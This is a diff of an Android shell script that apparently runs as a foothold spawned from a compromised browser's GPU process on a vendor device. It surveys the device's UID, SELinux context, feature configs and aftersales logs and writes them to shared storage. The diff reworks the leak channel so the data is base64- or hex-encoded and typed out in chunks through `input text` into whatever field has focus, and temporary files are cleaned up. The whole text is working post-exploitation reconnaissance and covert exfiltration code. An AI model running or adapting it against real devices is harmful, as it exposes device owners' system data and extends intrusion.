@@ -1,15 +1,14 @@
 #!/system/bin/sh
-# Item 16 iteration 8 read-only no-ADB survey.
+# Item 16 iteration 10 read-only no-ADB survey.
 # Runs as the focused platform_app sh child of the browser GPU process.
 
 OUT=/sdcard/Download/q8
 Q7=/sdcard/Download/q7
 T=/system/bin/toybox
 INPUT=/system/bin/input
-SUM=/sdcard/Download/.xp8sum.$$
+CHUNK=128
 
 cleanup() {
-  rm -f "$SUM" 2>/dev/null
   rm -f /sdcard/Download/.xp8w.$$ /sdcard/.xp8w.$$ 2>/dev/null
   rm -f /data/data/com.xp.xpbrowser/.xp8w.$$ 2>/dev/null
   rm -f /data/local/tmp/.xp8w.$$ 2>/dev/null
@@ -139,6 +138,7 @@ for f in /system/etc/xpfeature/*/system.json; do
   fi
 done
 
+q8_body=$(
 {
   printf 'XP8_START=1\n'
   printf 'XP8_TIME=%s\n' "$(date 2>&1 | one)"
@@ -183,11 +183,14 @@ done
   printf 'XP8_LIST|/data/Log/aftersales|END\n'
   printf 'XP8_XPFEATURE=%s\n' "${feature:--}"
   printf 'XP8_DONE=1\n'
-} > "$OUT" 2>&1
-q8_rc=$?
+} 2>&1
+)
 q8_ok=0
-[ "$q8_rc" -eq 0 ] && q8_ok=1
+if printf '%s\n' "$q8_body" > "$OUT" 2>/dev/null; then
+  q8_ok=1
+fi
 
+echo_body=$(
 {
   printf 'XP8_UID=%s\n' "$uid_num"
   printf 'XP8_CTX=%s\n' "$ctx_line"
@@ -217,31 +220,38 @@ q8_ok=0
   printf 'XP8_FILE_LOGA=%s\n' "$loga_file"
   printf 'XP8_FILE_CACHE=%s\n' "$cache_file"
   printf 'XP8_XPFEATURE=%s\n' "$feature"
+  printf 'XP8_ECHO_VERSION=10\n'
+  printf 'XP8_ECHO_CHUNK=%s\n' "$CHUNK"
   printf 'XP8_DONE=1\n'
-} > "$SUM" 2>&1
-
-if [ ! -s "$SUM" ]; then
-  SUM=/data/data/com.xp.xpbrowser/.xp8sum.$$
-  printf 'XP8_UID=%s\nXP8_DONE=1\n' "$id_line" > "$SUM" 2>/dev/null
-fi
+} 2>&1
+)
 
 echo_result=fail
 echo_chars=0
-if [ -x "$INPUT" ] && [ -s "$SUM" ]; then
-  enc=$("$T" base64 "$SUM" 2>/dev/null | "$T" tr -d '\r\n=' | "$T" tr '+/' '-_')
+msg=
+if [ -x "$INPUT" ] && [ -n "$echo_body" ]; then
+  enc=$(printf '%s' "$echo_body" | "$T" base64 2>/dev/null | "$T" tr -d '\r\n=' | "$T" tr '+/' '-_')
   enc_len=${#enc}
   if [ "$enc_len" -gt 0 ]; then
     msg="X8.$enc_len.$enc.END"
+  else
+    hex=$(printf '%s' "$echo_body" | "$T" od -An -v -tx1 2>/dev/null | "$T" tr -d ' \r\n')
+    hex_len=${#hex}
+    if [ "$hex_len" -gt 0 ]; then
+      msg="H8.$hex_len.$hex.END"
+    fi
+  fi
+fi
+if [ -n "$msg" ]; then
     echo_chars=${#msg}
     pos=1
     echo_result=ok
     while [ "$pos" -le "$echo_chars" ]; do
-      end=$((pos + 383))
+      end=$((pos + CHUNK - 1))
       chunk=$(printf '%s' "$msg" | "$T" cut -c "$pos-$end")
       "$INPUT" text "$chunk" </dev/null 2>/dev/null || echo_result=fail
       pos=$((end + 1))
-      "$T" sleep 0.1 2>/dev/null || true
+      "$T" sleep 0.08 2>/dev/null || true
     done
-  fi
 fi
 printf 'XP8_ECHO|input_text|%s|%s\n' "$echo_result" "$echo_chars" >> "$OUT" 2>/dev/null
